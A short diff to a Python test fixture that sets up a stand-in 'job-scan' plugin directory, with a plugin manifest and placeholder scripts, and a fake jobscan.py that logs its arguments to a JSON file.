-    _js2, _log2 = os.path.join(_sd, "jobscan.py"), os.path.join(_sd, "argv.json")
+    _js2root = os.path.join(_sd, "job-scan")        # a stand-in job-scan install (B-12)
+    os.makedirs(os.path.join(_js2root, ".claude-plugin"))
+    os.makedirs(os.path.join(_js2root, "scripts"))
+    open(os.path.join(_js2root, ".claude-plugin", "plugin.json"), "w").write('{"name": "job-scan"}\n')
+    for _n2 in ("guard.py", "jsetup.py"):
+        open(os.path.join(_js2root, "scripts", _n2), "w").write("# stand-in\n")
+    _js2, _log2 = os.path.join(_js2root, "scripts", "jobscan.py"), os.path.join(_sd, "argv.json")
     open(_js2, "w", encoding="utf-8").write(
         "import json, sys\nopen(%r, 'w').write(json.dumps(sys.argv[1:]))\n"
         "print(json.dumps({'ok': True}))\n" % _log2)
